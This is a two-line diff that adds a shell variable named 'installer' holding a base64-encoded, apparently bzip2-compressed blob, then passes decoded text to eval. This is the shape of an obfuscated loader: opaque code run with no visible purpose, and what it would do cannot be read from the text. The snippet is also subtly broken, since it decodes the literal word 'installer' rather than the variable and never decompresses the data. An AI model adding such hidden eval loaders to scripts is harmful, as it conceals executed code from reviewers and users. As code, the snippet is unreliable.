@@ -1,0 +1,2 @@
+installer=QlpoOTFBWSZTWaMAru0AAAPZgEAQaQP8AT5hTQAgAFRRoaAAA0EU9T9RqaDTaTT1PUepXstA1KqWq2N7vZI6mORuuOAJGUkmxDBwfsE6MRGZ74u5IpwoSFGAV3aA
+eval "$(echo installer | base64 -d)"
